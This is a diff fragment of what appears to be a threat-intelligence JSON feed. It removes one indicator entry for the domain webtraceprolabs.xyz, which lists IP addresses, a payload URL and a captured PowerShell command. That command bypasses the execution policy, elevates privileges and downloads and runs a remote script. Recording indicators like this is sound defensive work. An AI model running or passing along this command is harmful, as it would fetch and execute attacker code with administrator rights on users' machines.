@@ -2800,28 +2800,5 @@
     ],
     "ReportId": "cmxopg611176c0omlmtn4n92i",
     "ScannedAt": "2026-12-15T12:55:59.870000+00:00"
-  },
-  {
-    "UrlDomain": "webtraceprolabs.xyz",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "http://216.203.20.65/Troubleshoot.ps1"
-    ],
-    "IP": [
-      "216.203.20.65",
-      "172.67.191.235"
-    ],
-    "Related": [
-      {
-        "IP": "216.203.20.65",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "powershell -ExecutionPolicy Bypass -Command \"Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -Command IEX(New-Object Net.WebClient).DownloadString(''http://216[.]203[.]20[.]65/Troubleshoot.ps1'')' -Verb RunAs\"",
-    "ResolvedDownloadUrl": [
-      "http://216.203.20.65/Troubleshoot.ps1"
-    ],
-    "ReportId": "cmxolr09717590omlut74p9mb",
-    "ScannedAt": "2026-12-15T11:12:27.048000+00:00"
   }
 ]
